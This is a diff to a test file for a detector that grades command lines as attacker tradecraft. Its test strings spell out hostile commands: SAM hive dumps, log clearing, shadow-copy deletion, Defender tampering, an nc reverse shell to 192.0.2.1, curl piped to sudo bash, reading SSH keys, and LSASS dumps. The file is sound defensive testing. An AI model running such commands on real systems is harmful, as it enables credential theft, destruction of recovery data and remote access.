@@ -1,5 +1,14 @@
 import { describe, it, expect } from "vitest";
-import { tradecraftSignal } from "../../src/analysis/tradecraftRules.js";
+import { expectLinearScan } from "../helpers/growth.js";
+import { onePassRegex } from "../../src/analysis/onePassRegex.js";
+import {
+  STRONG_CMD,
+  STRONG_CMD_WRITTEN,
+  SUSP_CMD,
+  SUSP_CMD_WRITTEN,
+  TRADECRAFT_RULES,
+  tradecraftSignal,
+} from "../../src/analysis/tradecraftRules.js";
 import { reconTechniques } from "../../src/analysis/reconTechniques.js";
 
 // Each case is a real (or representative) command line drawn from the DFIR Report corpus.
@@ -25,6 +34,20 @@ describe("tradecraftRules — strong (High) attacker tradecraft", () => {
     expect(sig("", "C:\\Windows\\Temp\\rwdrv.sys")?.weight).toBe("strong");
     expect(sig("", "C:\\Users\\Public\\hlpdrv.sys")?.mitre).toContain("T1562.001");
     expect(sig("WinRing0x64.sys", "")?.weight).toBe("strong");
+  });
+
+  it("flags a save of the SAM hive like the SECURITY and SYSTEM hives (#4161)", () => {
+    for (const cmd of [
+      "reg save HKLM\\SAM out.hiv",
+      "reg.exe save HKLM\\SAM out.hiv",
+      '"C:\\Windows\\System32\\reg.exe" save hklm\\sam out.hiv',
+      "reg.exe save HKEY_LOCAL_MACHINE\\SAM out.hiv",
+      "reg.exe save HKLM\\SECURITY out.hiv",
+    ]) {
+      expect(sig(cmd), cmd).toEqual({ weight: "strong", mitre: ["T1003.002"] });
+    }
+    expect(sig("reg.exe save HKLM\\SOFTWARE out.hiv")).toBeNull();
+    expect(sig("reg.exe query HKLM\\SAM")).toBeNull();
   });
 
   it("flags LSA / UAC policy tampering with the right technique", () => {
@@ -492,5 +515,343 @@ describe("tradecraftRules — Linux/Unix attacker tradecraft", () => {
     ]) {
       expect(sig(cmd), cmd).toBeNull();
     }
+  });
+});
+
+describe("tradecraftRules — log clearing, backup deletion and journal deletion in any spelling (#4193)", () => {
+  const SYS = "C:\\Windows\\System32\\";
+  const ACTS: [program: string, args: string, technique: string][] = [
+    ["wevtutil", "cl Security", "T1070.001"],
+    ["wevtutil", "clear-log Security", "T1070.001"],
+    ["wbadmin", "delete backup -keepVersions:0 -quiet", "T1490"],
+    ["fsutil", "usn deletejournal /d C:", "T1070"],
+  ];
+
+  it.each(ACTS)("grades `%s %s` strong with %s alone, however the program is named", (prog, args, id) => {
+    for (const cmd of [
+      `${prog} ${args}`,
+      `${prog}.exe ${args}`,
+      `${prog}.exe  ${args}`,
+      `${SYS}${prog}.exe ${args}`,
+      `"${SYS}${prog}.exe" ${args}`,
+      `& '${SYS}${prog}.exe' ${args}`,
+      `cmd.exe /c "${prog}.exe ${args}"`,
+    ]) {
+      expect(sig(cmd), cmd).toEqual({ weight: "strong", mitre: [id] });
+    }
+  });
+
+  it("leaves the ordinary uses of the same programs alone", () => {
+    for (const cmd of [
+      "wevtutil.exe el",
+      "wevtutil.exe qe System /c:5 /f:text",
+      "wevtutil.exe gl Security",
+      "wevtutil.exe sl Security /ms:1073741824",
+      "wevtutil.exe im C:\\Setup\\provider.man",
+      "wevtutil.exe epl Security C:\\Logs\\security.evtx",
+      "wbadmin.exe get versions",
+      "wbadmin.exe start backup -backupTarget:E: -include:C: -quiet",
+      "wbadmin.exe start systemstatebackup -backupTarget:E:",
+      "fsutil.exe usn queryjournal C:",
+      "fsutil.exe usn createjournal m=1000 a=100 C:",
+      "fsutil.exe behavior query DisableLastAccess",
+      "Write-Host 'wbadmin failed to delete backup set'",
+    ]) {
+      expect(sig(cmd), cmd).toBeNull();
+    }
+  });
+});
+
+describe("tradecraftRules — dual-use commands in any spelling of the program name (#4203)", () => {
+  const SYS = "C:\\Windows\\System32\\";
+  const spellings = (prog: string, args: string) => [
+    `${prog} ${args}`,
+    `${prog}.exe ${args}`,
+    `${prog}.exe  ${args}`,
+    `${SYS}${prog}.exe ${args}`,
+    `"${SYS}${prog}.exe" ${args}`,
+    `& '${SYS}${prog}.exe' ${args}`,
+    `cmd.exe /c "${prog}.exe ${args}"`,
+  ];
+
+  it.each([
+    ["net", "stop MSSQLSERVER", "weak", "T1489"],
+    ["net1", "stop VeeamBackupSvc /y", "weak", "T1489"],
+    ["cmdkey", "/list", "weak", "T1555"],
+    ["setspn", "-Q */*", "weak", "T1558.003"],
+    ["net", "localgroup administrators svc-example /add", "strong", "T1098.007"],
+  ])("grades `%s %s` %s with %s alone, however the program is named", (prog, args, weight, id) => {
+    for (const cmd of spellings(prog, args)) expect(sig(cmd), cmd).toEqual({ weight, mitre: [id] });
+  });
+
+  it("marks an added Run key as suspicious however reg is named", () => {
+    const key = "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run";
+    for (const cmd of spellings("reg", `add ${key} /v Updater /d C:\\Tools\\a.exe /f`))
+      expect(SUSP_CMD.test(cmd), cmd).toBe(true);
+    for (const args of [`query ${key}`, `delete ${key} /v Updater /f`, "add HKCU\\Software\\Example /v A /f"])
+      for (const cmd of spellings("reg", args)) expect(SUSP_CMD.test(cmd), cmd).toBe(false);
+  });
+
+  it("leaves the ordinary uses of the same programs alone", () => {
+    for (const [prog, args] of [
+      ["net", "stop spooler"],
+      ["net", "start VeeamBackupSvc"],
+      ["net", "use Z: \\\\fs01.example.test\\share"],
+      ["cmdkey", "/delete:fs01.example.test"],
+    ])
+      for (const cmd of spellings(prog, args)) expect(sig(cmd), cmd).toBeNull();
+  });
+});
+
+// Log clearing, backup, journal and shadow-copy deletion started through Start-Process, where the
+// program name and the action are two separate arguments (#4213).
+describe("tradecraftRules — recovery and log destruction through Start-Process (#4213)", () => {
+  const SYS = "C:\\Windows\\System32\\";
+  const ACTS: [program: string, words: string[], technique: string][] = [
+    ["wevtutil", ["cl", "Security"], "T1070.001"],
+    ["wbadmin", ["delete", "backup", "-quiet"], "T1490"],
+    ["fsutil", ["usn", "deletejournal", "/d", "C:"], "T1070"],
+    ["vssadmin", ["delete", "shadows", "/all"], "T1490"],
+    ["bcdedit", ["/set", "{default}", "recoveryenabled", "no"], "T1490"],
+  ];
+
+  it.each(ACTS)("grades %s %j strong with %s alone", (prog, words, id) => {
+    const args = words.join(" ");
+    const list = words.map((w) => `'${w}'`);
+    for (const cmd of [
+      `Start-Process ${prog} -ArgumentList '${args}'`,
+      `Start-Process ${prog}.exe -ArgumentList "${args}"`,
+      `Start-Process -FilePath '${SYS}${prog}.exe' -WindowStyle Hidden -Wait -ArgumentList '${args}'`,
+      `Start-Process ${prog}.exe -Verb RunAs -Args '${args}'`,
+      `Start-Process ${prog}.exe -ArgumentList ${list.join(",")}`,
+      `Start-Process ${prog}.exe -ArgumentList @(${list.join(", ")})`,
+      `Start-Process ${prog}.exe '${args}'`,
+    ])
+      expect(sig(cmd), cmd).toEqual({ weight: "strong", mitre: [id] });
+  });
+
+  it("needs the action to belong to the same command", () => {
+    for (const cmd of [
+      "Start-Process wevtutil.exe -ArgumentList 'qe Security /c:5'",
+      "Start-Process wevtutil.exe -ArgumentList 'epl','Security','C:\\Logs\\s.evtx'",
+      "Start-Process wbadmin.exe -ArgumentList 'start','backup'",
+      "Start-Process fsutil.exe -ArgumentList 'usn','queryjournal','C:'",
+      "Start-Process vssadmin.exe -ArgumentList 'list','shadows'",
+      "Start-Process bcdedit.exe -ArgumentList '/enum'",
+      "wevtutil gl Security -a 'cl'",
+      "Start-Process wevtutil.exe -Wait; Start-Example -ArgumentList 'cl'",
+      "Start-Process wevtutil.exe -Wait | Start-Example -ArgumentList 'cl'",
+      "Start-Process wevtutil.exe -Wait\nStart-Example -ArgumentList 'cl'",
+      "Write-Host 'wevtutil can clear logs'",
+    ])
+      expect(sig(cmd), cmd).toBeNull();
+  });
+
+  it.each([
+    ["wevtutil", "cl Security"],
+    ["wbadmin", "delete backup"],
+    ["fsutil", "usn deletejournal"],
+  ])("reads a long line that repeats %s in linear time", (prog, args) => {
+    const rules = TRADECRAFT_RULES.filter((rule) => rule.re.test(`${prog} ${args}`));
+    expect(rules).toHaveLength(1);
+    const run = (n: number) => rules[0].re.test(`${prog} -Arg `.repeat(n));
+    expect(expectLinearScan(`${prog} rule`, run, 1000)).toBe(false);
+  });
+});
+
+// A command line comes from evidence, so an attacker chooses how often a program name is repeated on it.
+describe("tradecraftRules — a long command line is read in linear time (#4227)", () => {
+  const rulesFor = (cmd: string) => TRADECRAFT_RULES.filter((rule) => rule.re.test(cmd));
+
+  it.each([
+    ["the shadow-copy rule", "vssadmin delete shadows", "vssadmin"],
+    ["the boot-settings rule", "bcdedit /set recoveryenabled no", "bcdedit"],
+    ["the backup rule", "wbadmin delete catalog", "wbadmin"],
+  ])("%s, with the program name repeated", (label, match, word) => {
+    const rules = rulesFor(match);
+    expect(rules).toHaveLength(1);
+    for (const gap of [" ", "\r"]) {
+      const run = (n: number) => tradecraftSignal("", `${word}${gap}`.repeat(n), rules);
+      expect(expectLinearScan(label, run, 500)).toBeNull();
+    }
+  });
+
+  // Many services stopped on one line is ordinary ransomware preparation, and has three parts to find.
+  it.each([
+    ["net stop", 'net stop "SvcA1" /y & '],
+    ["sc config", "sc config SvcA1 start= disabled & "],
+  ])("the Defender service rule, on a chain of `%s`", (label, link) => {
+    const rules = rulesFor("net stop WinDefend");
+    expect(rules).toHaveLength(1);
+    const run = (n: number) => tradecraftSignal("", link.repeat(n), rules);
+    expect(expectLinearScan(label, run, 40)).toBeNull();
+  });
+});
+
+// The rules are tested in a converted form (onePassRegex.ts). It must match exactly what the pattern as
+// written matches. A new rule with an open run needs a command here that it matches.
+describe("tradecraftRules — the converted rules match what the written ones match (#4227)", () => {
+  const COMMANDS = [
+    "Set-MpPreference -DisableRealtimeMonitoring 1 -MapsReporting 0 -ExclusionPath C:\\Temp",
+    "Add-MpPreference -ExclusionProcess a.exe",
+    "Uninstall-WindowsFeature -Name Windows-Defender",
+    "net.exe stop WinDefend & sc config Sense start= disabled",
+    "TamperProtection /d 0 & RunAsPPL /d 0 & DisableRestrictedAdmin /d 0",
+    "SystemSettingsAdminFlows.exe Defender 1",
+    "reg add HKLM\\SYSTEM\\Services\\mpssvc /v Start /d 4 & reg add HKCU\\Example\\Run",
+    "UseLogonCredential /d 1 & EnableLUA /d 0 & ConsentPromptBehaviorAdmin /d 0",
+    "msiexec.exe /quiet /i https://example.com/a.msi",
+    "curl -T a.zip https://example.com/x | sudo bash",
+    "nxc smb 192.0.2.1 -M lsassy --ntds --sam",
+    "esentutl.exe /y /vss C:\\Windows\\ntds.dit & ntdsutil ac i ntds ifm",
+    "reg.exe save HKLM\\SAM a.hiv & reg save HKLM\\x \\sam",
+    "psql -c SELECT from credentials",
+    "wbadmin.exe start backup -include:C:\\ntds.dit & wbadmin delete catalog",
+    "robocopy C:\\Example \\Cookies & copy a \\Login Data",
+    "sc.exe create SvcA1 binPath= C:\\ProgramData\\a.exe & sc create SvcB2 binpath=C:\\Temp\\b.dll",
+    '"net1.exe" group "Domain Admins" user01 /add',
+    "qemu-system-x86_64.exe -nic user,hostfwd=tcp::2222-:22",
+    "vssadmin.exe delete shadows & vssadmin resize shadowstorage",
+    "wmic.exe shadowcopy delete & Win32_ShadowCopy | Remove-WmiObject",
+    "bcdedit.exe /set recoveryenabled no & bcdedit /set safeboot & bootcfg safeboot",
+    "Get-VM | Stop-VM",
+    "a.exe --encrypt x --path C:\\ & a.exe --path C:\\ --enc",
+    "net stop VeeamBackupSvc & taskkill /f /im sqlservr.exe",
+    "wmic.exe /node:192.0.2.1 process call create a.exe",
+    "psexec.exe @hosts.txt & ssh.exe -R 1:2:3 & ssh -D 1080 & plink -R 1 & portfwd -R 1",
+    "nc.exe 192.0.2.1 443 -e /bin/sh & nc 192.0.2.1 -e cmd.exe",
+    "rclone.exe copy C:\\Example mega:x & restic backup -r rest:http://192.0.2.1",
+    "rar.exe a -ep1 a.rar",
+    "Invoke-RestMethod https://example.com/_bulk -Method Post -Body x -InFile a",
+    "ftp.exe -s:a.txt & bitsadmin.exe /transfer x /upload https://example.com",
+    "anydesk.exe --silent --set-password",
+    "Add-Type -MemberDefinition x -Name AdjPriv",
+    "rm -rf a.tgz ~/.bash_history",
+    "echo x >\n.bash_history ; ln -s /dev/null ~/.zsh_history",
+    "cat /srv/app/.env /root/.ssh/id_rsa",
+    "tar czf a.tgz /tmp/x dump.sql",
+    "rundll32 comsvcs.dll, MiniDump 1 a.dmp & procdump -ma lsass",
+    "certutil.exe -f -urlcache https://example.com/a",
+  ];
+  const JOINS = [
+    " ",
+    " ",
+    " ",
+    " ",
+    "  ",
+    "",
+    "\n",
+    "\r",
+    "\r\n",
+    "\u2028",
+    "\u2029",
+    ' "',
+    "' ",
+    ";",
+    "|",
+    ">",
+  ];
+
+  // mulberry32: the same texts on every run.
+  const random = (seed: number) => () => {
+    seed = (seed + 0x6d2b79f5) | 0;
+    let t = Math.imul(seed ^ (seed >>> 15), 1 | seed);
+    t = (t + Math.imul(t ^ (t >>> 7), 61 | t)) ^ t;
+    return ((t ^ (t >>> 14)) >>> 0) / 4294967296;
+  };
+
+  // One to three commands, their words dropped, repeated, moved and joined by spaces, line ends or
+  // punctuation.
+  const mixedTexts = (count: number): string[] => {
+    const next = random(4227);
+    const pick = <T>(from: readonly T[]): T => from[Math.floor(next() * from.length)];
+    return Array.from({ length: count }, (_, i) => {
+      const extra = Array.from({ length: Math.floor(next() * 3) }, () => pick(COMMANDS));
+      const words = [COMMANDS[i % COMMANDS.length], ...extra].flatMap((cmd) => cmd.split(" "));
+      const mixed = words.flatMap((word) => {
+        const roll = next();
+        if (roll < 0.06) return [];
+        if (roll < 0.14) return [word, word];
+        return roll < 0.24 ? [pick(words), word] : [word];
+      });
+      const lineEnds = next() < 0.5;
+      return mixed
+        .map((word) => {
+          const join = next() < 0.8 ? " " : pick(JOINS);
+          return word + (lineEnds || !/[\n\r\u2028\u2029]/.test(join) ? join : " ");
+        })
+        .join("");
+    });
+  };
+
+  it("on commands with their words dropped, repeated, moved and split over lines", () => {
+    const pairs = [
+      ...TRADECRAFT_RULES.map((rule) => ({ written: rule.re, converted: onePassRegex(rule.re) })),
+      { written: STRONG_CMD_WRITTEN, converted: STRONG_CMD },
+      { written: SUSP_CMD_WRITTEN, converted: SUSP_CMD },
+    ].filter(({ written, converted }) => converted !== written);
+    expect(pairs.length).toBeGreaterThan(50);
+
+    const texts = mixedTexts(4000);
+    for (const { written, converted } of pairs) {
+      const matched = texts.filter((text) => written.test(text));
+      expect(matched.length, `add a command that ${written} matches`).toBeGreaterThan(20);
+      expect(matched.length, `${written} matches every text`).toBeLessThan(texts.length);
+      const differs = texts.find((text) => written.test(text) !== converted.test(text));
+      expect(differs, String(written)).toBeUndefined();
+    }
+  });
+});
+
+// The command that Start-Process runs is graded as the plain command is, however the script writes its
+// arguments (#4226).
+describe("tradecraftRules — any command started through Start-Process (#4226)", () => {
+  const forms = (prog: string, words: string[]): string[] => {
+    const quoted = words.map((w) => `'${w}'`);
+    return [
+      `Start-Process ${prog} -ArgumentList '${words.join(" ")}'`,
+      `Start-Process ${prog}.exe -ArgumentList ${quoted.join(",")}`,
+      `Start-Process ${prog} -Wait -ArgumentList ${words.join(",")}`,
+      `Start-Process ${prog}.exe -ArgumentList @(\n  ${quoted.join("\n  ")}\n)`,
+      `Start-Process ${prog}.exe \`\r\n  -ArgumentList '${words.join(" ")}'`,
+      `Start-Process -ArgumentList ${quoted.join(",")} -FilePath ${prog}.exe -Wait`,
+      `saps ${prog} '${words.join(" ")}'`,
+    ];
+  };
+
+  it.each([
+    ["wbadmin", ["delete", "catalog", "-quiet"], "strong", "T1490"],
+    ["wbadmin", ["delete", "systemstatebackup"], "strong", "T1490"],
+    ["bcdedit", ["/set", "bootstatuspolicy", "ignoreallfailures"], "strong", "T1490"],
+    ["wmic", ["shadowcopy", "delete"], "strong", "T1490"],
+    ["vssadmin", ["resize", "shadowstorage", "/maxsize=401MB"], "strong", "T1490"],
+    ["wevtutil", ["cl", "Security"], "strong", "T1070.001"],
+    ["fsutil", ["usn", "deletejournal", "/d", "C:"], "strong", "T1070"],
+    ["sc", ["stop", "WinDefend"], "strong", "T1562.001"],
+    ["net", ["localgroup", "administrators", "bob", "/add"], "strong", "T1098.007"],
+    ["net", ["stop", "MSSQLSERVER"], "weak", "T1489"],
+    ["cmdkey", ["/list"], "weak", "T1555"],
+  ])("grades %s %j %s with %s", (prog, words, weight, id) => {
+    for (const cmd of forms(prog, words)) expect(sig(cmd), cmd).toEqual({ weight, mitre: [id] });
+  });
+
+  it("gives an ordinary command in the same forms no grade", () => {
+    for (const [prog, words] of [
+      ["net", ["stop", "spooler"]],
+      ["net", ["start", "MSSQLSERVER"]],
+      ["wbadmin", ["get", "versions"]],
+      ["cmdkey", ["/delete:fs01.example.test"]],
+      ["msiexec", ["/i", "C:\\Temp\\app.msi", "/quiet"]],
+    ] as [string, string[]][])
+      for (const cmd of forms(prog, words)) expect(sig(cmd), cmd).toBeNull();
+  });
+
+  it("does not join two commands", () => {
+    for (const cmd of [
+      "Start-Process wbadmin -ArgumentList 'get','versions'; Write-Host 'delete','catalog'",
+      "Start-Process net -ArgumentList 'stop'\nGet-Service MSSQLSERVER",
+      "Start-Process cmdkey -Wait\nGet-ChildItem /list",
+    ])
+      expect(sig(cmd), cmd).toBeNull();
   });
 });
